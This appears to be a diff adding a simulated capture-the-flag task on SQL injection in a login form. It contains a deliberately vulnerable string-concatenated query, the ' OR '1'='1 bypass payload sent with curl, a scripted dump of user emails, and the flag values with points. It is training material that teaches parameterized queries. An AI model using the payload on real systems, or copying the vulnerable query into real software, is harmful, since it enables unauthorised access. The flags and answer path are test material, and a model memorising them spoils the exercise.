@@ -1,0 +1,57 @@
+id: sqli-001
+title: "SQLi in Login Form"
+description: "Exploit string-concat SQL in a login endpoint using realistic commands (curl/psql) and propose a fix."
+difficulty: easy
+tags:
+  - web
+  - sqli
+  - mitre-T1190
+filesystem:
+  /:
+    files:
+      - name: server.js
+        content: |
+          // Vulnerable login handler (string concat)
+          const query = "SELECT * FROM users WHERE email = '" + user + "' AND password = '" + pass + "';";
+          // TODO: parameterize: db.query("SELECT * FROM users WHERE email = $1 AND password = $2", [user, pass]);
+commands:
+  "cat server.js":
+    output: |
+      Vulnerable query:
+      SELECT * FROM users WHERE email = '<user>' AND password = '<pass>';
+      Risk: string concat. Fix with parameterized queries.
+    reveals:
+      - flag: "read_code"
+  "curl -X POST http://app.local/login -d \"email=admin@example.com&password=wrong\"":
+    output: "HTTP 401 Unauthorized"
+  "curl -X POST http://app.local/login -d \"email=admin@example.com' OR '1'='1&password=anything\"":
+    requires:
+      - "read_code"
+    output: |
+      HTTP 200 OK
+      Auth bypassed via SQLi. Session issued.
+      Mitigation: parameterized queries or ORM bindings.
+    reveals:
+      - flag: "FLAG{sqli_bypass}"
+  "psql -c \"SELECT email FROM users;\"":
+    requires:
+      - "FLAG{sqli_bypass}"
+    output: |
+      email
+      --------------
+      admin@example.com
+      alice@example.com
+      bob@example.com
+      (3 rows)
+      Lesson: limit DB permissions and parameterize inputs.
+    reveals:
+      - flag: "FLAG{sql_dump}"
+flags:
+  - id: sqli_bypass
+    flag_value: "FLAG{sqli_bypass}"
+    description: "Bypassed login via SQL injection (ATT&CK T1190); needs parameterized queries."
+    points: 40
+  - id: sqli_dump
+    flag_value: "FLAG{sql_dump}"
+    description: "Dumped user emails via SQLi; demonstrates impact and principle of least privilege."
+    points: 30
